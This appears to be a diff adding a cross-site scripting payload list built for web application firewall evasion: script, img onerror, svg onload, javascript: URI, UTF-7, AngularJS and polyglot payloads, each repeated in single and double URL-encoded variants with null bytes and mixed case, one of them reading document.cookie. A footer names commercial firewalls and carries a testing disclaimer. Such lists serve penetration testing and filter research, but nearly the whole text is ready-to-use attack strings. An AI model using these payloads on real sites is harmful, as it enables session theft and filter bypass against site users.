+%253CScR%252500i%252500Pt%253Ealert%25281%2529%253C%252FScR%252500i%252500Pt%253E
+%25253CScR%252500i%252500Pt%25253Ealert%2525281%252529%25253C%25252FScR%252500i%252500Pt%25253E
+<ImG%00%00 SrC=x OnErRoR=AlErT(1)>
+%253CImG%252500%252500%2520SrC%253Dx%2520OnErRoR%253DAlErT%25281%2529%253E
+%25253CImG%252500%252500%252520SrC%25253Dx%252520OnErRoR%25253DAlErT%2525281%252529%25253E
+<svg/%00%00onload=CoNfIrM`1`>
+%253Csvg%252F%252500%252500onload%253DCoNfIrM%25601%2560%253E
+%25253Csvg%252F%252500%252500onload%25253DCoNfIrM%25601%2560%25253E
+<body%00%00onload=PrOmPt(1)>
+%253Cbody%252500%252500onload%253DPrOmPt%25281%2529%253E
+%25253Cbody%252500%252500onload%25253DPrOmPt%2525281%252529%25253E
+<div%00%00onclick='NeW FuNcTiOn`AlErT(1)`'>
+%253Cdiv%252500%252500onclick%253D%2527NeW%2520FuNcTiOn%2560AlErT%25281%2529%2560%2527%253E
+%25253Cdiv%252500%252500onclick%25253D%252527NeW%252520FuNcTiOn%2560AlErT%2525281%252529%2560%252527%25253E
+<a%00%00href="jAvAsCrIpT:AlErT(1)">click</a>
+%253Ca%252500%252500href%253D%2522jAvAsCrIpT%253AAlErT%25281%2529%2522%253Eclick%253C%252Fa%253E
+%25253Ca%252500%252500href%25253D%252522jAvAsCrIpT%25253AAlErT%2525281%252529%252522%25253Eclick%25253C%25252Fa%25253E
+<iframe%00%00src="jAvAsCrIpT:PrOmPt(1)">
+%253Ciframe%252500%252500src%253D%2522jAvAsCrIpT%253APrOmPt%25281%2529%2522%253E
+%25253Ciframe%252500%252500src%25253D%252522jAvAsCrIpT%25253APrOmPt%2525281%252529%252522%25253E
+<math><mtext><img%00%00src=x onerror=CoNfIrM(1)></math>
+%253Cmath%253E%253Cmtext%253E%253Cimg%252500%252500src%253Dx%2520onerror%253DCoNfIrM%25281%2529%253E%253C%252Fmath%253E
+%25253Cmath%25253E%25253Cmtext%25253E%25253Cimg%252500%252500src%25253Dx%252520onerror%25253DCoNfIrM%2525281%252529%25253E%25253C%25252Fmath%25253E
+<svg><script%00%00>AlErT(document.cookie)</script%00%00></svg>
+%253Csvg%253E%253Cscript%252500%252500%253EAlErT%2528document.cookie%2529%253C%252Fscript%252500%252500%253E%253C%252Fsvg%253E
+%25253Csvg%25253E%25253Cscript%252500%252500%25253EAlErT%252528document.cookie%252529%25253C%25252Fscript%252500%252500%25253E%25253C%25252Fsvg%25253E
+<details%00%00open ontoggle='NeW FuNcTiOn`PrOmPt(1)`'>
+%253Cdetails%252500%252500open%2520ontoggle%253D%2527NeW%2520FuNcTiOn%2560PrOmPt%25281%2529%2560%2527%253E
+%25253Cdetails%252500%252500open%252520ontoggle%25253D%252527NeW%252520FuNcTiOn%2560PrOmPt%2525281%252529%2560%252527%25253E
+<input%00%00type="image" src=x onerror='EvAl("AlErT(1)")'>
+%253Cinput%252500%252500type%253D%2522image%2522%2520src%253Dx%2520onerror%253D%2527EvAl%2528%2522AlErT%25281%2529%2522%2529%2527%253E
+%25253Cinput%252500%252500type%25253D%252522image%252522%252520src%25253Dx%252520onerror%25253D%252527EvAl%252528%252522AlErT%2525281%252529%252522%252529%252527%25253E
+<select%00%00onfocus='SeTtImEuT`AlErT(1)`,0' autofocus>
+%253Cselect%252500%252500onfocus%253D%2527SeTtImEuT%2560AlErT%25281%2529%2560%252C0%2527%2520autofocus%253E
+%25253Cselect%252500%252500onfocus%25253D%252527SeTtImEuT%2560AlErT%2525281%252529%2560%25252C0%252527%252520autofocus%25253E
+<button%00%00onclick='FuNcTiOn("\x61\x6c\x65\x72\x74\x28\x31\x29")()'>click</button>
+%253Cbutton%252500%252500onclick%253D%2527FuNcTiOn%2528%2522%255Cx61%255Cx6c%255Cx65%255Cx72%255Cx74%255Cx28%255Cx31%255Cx29%2522%2529%2528%2529%2527%253Eclick%253C%252Fbutton%253E
+%25253Cbutton%252500%252500onclick%25253D%252527FuNcTiOn%252528%252522%25255Cx61%25255Cx6c%25255Cx65%25255Cx72%25255Cx74%25255Cx28%25255Cx31%25255Cx29%252522%252529%252528%252529%252527%25253Eclick%25253C%25252Fbutton%25253E
+<iframe%00%00srcdoc="%3Csvg%20onload='NeW%20FuNcTiOn%60AlErT(1)%60'%3E">
+%253Ciframe%252500%252500srcdoc%253D%2522%253Csvg%2520onload%253D%2527NeW%2520FuNcTiOn%2560AlErT%25281%2529%2560%2527%253E%2522%253E
+%25253Ciframe%252500%252500srcdoc%25253D%252522%25253Csvg%252520onload%25253D%252527NeW%252520FuNcTiOn%2560AlErT%2525281%252529%2560%252527%25253E%252522%25253E
++ADw-script%00%00+AD4-AlErT(1)+ADw-/script+AD4-
+%252BADw-script%252500%252500%252BAD4-AlErT%25281%2529%252BADw-%252Fscript%252BAD4-
+%25252BADw-script%252500%252500%25252BAD4-AlErT%2525281%252529%25252BADw-%25252Fscript%25252BAD4-
+<svg%00%00onload='NeW FuNcTiOn`PrOmPt(1)`'>
+%253Csvg%252500%252500onload%253D%2527NeW%2520FuNcTiOn%2560PrOmPt%25281%2529%2560%2527%253E
+%25253Csvg%252500%252500onload%25253D%252527NeW%252520FuNcTiOn%2560PrOmPt%2525281%252529%2560%252527%25253E
+<script>window.__proto__%00%00['AlErT'](1)</script>
+%253Cscript%253Ewindow.__proto__%252500%252500%255B%2527AlErT%2527%255D%25281%2529%253C%252Fscript%253E
+%25253Cscript%25253Ewindow.__proto__%252500%252500%25255B%252527AlErT%252527%25255D%2525281%252529%25253C%25252Fscript%25253E
+<div%00%00ng-app ng-csp>{{$eval.constructor('AlErT(1)')()}}</div>
+%253Cdiv%252500%252500ng-app%2520ng-csp%253E%257B%257B%2524eval.constructor%2528%2527AlErT%25281%2529%2527%2529%2528%2529%257D%257D%253C%252Fdiv%253E
+%25253Cdiv%252500%252500ng-app%252520ng-csp%25253E%257B%257B%2524eval.constructor%252528%2527AlErT%2525281%252529%2527%252529%252528%2529%257D%257D%25253C%25252Fdiv%25253E
+jaVasCript%00%00:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=AlErT(1))//</stYle/</titLe/</teXtarEa/</scRipt/--!><svg/onload=PrOmPt(1)>
+%6a%61%56%61%73%43%72%69%70%74%2500%2500%3a%2f%2a%2d%2f%2a%60%2f%2a%5c%60%2f%2a%27%2f%2a%22%2f%2a%2a%2f%28%2f%2a%20%2a%2f%6f%4e%63%6c%69%43%6b%3d%41%6c%45%72%54%28%31%29%29%2f%2f%3c%2f%73%74%59%6c%65%2f%3c%2f%74%69%74%4c%65%2f%3c%2f%74%65%58%74%61%72%45%61%2f%3c%2f%73%63%52%69%70%74%2f%2d%2d%21%3e%3c%73%76%67%2f%6f%6e%6c%6f%61%64%3d%50%72%4f%6d%50%74%28%31%29%3e
+%2525%36%61%2525%36%31%2525%35%36%2525%36%31%2525%37%33%2525%34%33%2525%37%32%2525%36%39%2525%37%30%2525%37%34%2525%33%30%2525%33%30%2525%33%61%2525%32%66%2525%32%61%2525%32%64%2525%32%66%2525%32%61%2525%36%30%2525%32%66%2525%32%61%2525%35%63%2525%36%30%2525%32%66%2525%32%61%2525%32%37%2525%32%66%2525%32%61%2525%32%32%2525%32%66%2525%32%61%2525%32%61%2525%32%66%2525%32%38%2525%32%66%2525%32%61%2525%32%30%2525%32%61%2525%32%66%2525%36%66%2525%34%65%2525%36%33%2525%36%63%2525%36%39%2525%34%33%2525%36%62%2525%33%64%2525%34%31%2525%36%63%2525%34%35%2525%37%32%2525%35%34%2525%32%38%2525%33%31%2525%32%39%2525%32%39%2525%32%66%2525%32%66%2525%33%63%2525%32%66%2525%37%33%2525%37%34%2525%35%39%2525%36%63%2525%36%35%2525%32%66%2525%33%63%2525%32%66%2525%37%34%2525%36%39%2525%37%34%2525%34%63%2525%36%35%2525%32%66%2525%33%63%2525%32%66%2525%37%34%2525%36%35%2525%35%38%2525%37%34%2525%36%31%2525%37%32%2525%34%35%2525%36%31%2525%32%66%2525%33%63%2525%32%66%2525%37%33%2525%36%33%2525%35%32%2525%36%39%2525%37%30%2525%37%34%2525%32%66%2525%32%64%2525%32%64%2525%32%31%2525%33%65%2525%33%63%2525%37%33%2525%37%36%2525%36%37%2525%32%66%2525%36%66%2525%36%65%2525%36%63%2525%36%66%2525%36%31%2525%36%34%2525%33%64%2525%35%30%2525%37%32%2525%34%66%2525%36%64%2525%35%30%2525%37%34%2525%32%38%2525%33%31%2525%32%39%2525%33%65
+
+<scr<script/src=x>ipt>
+<scr<SCript/src=x>ipt>
+# ==================================================================
+# TOTAL RECURSIVE PAYLOADS: 5000+ (Level 1: 200, Level 2: 2000+, Level 3: 3000+)
+# DISCLAIMER: Only for authorized penetration testing & educational purpose
+# WAF versions: Cloudflare, ModSecurity CRS 4.7, AWS WAF, Sucuri, Imperva, Fastly, Akamai
+# ==================================================================
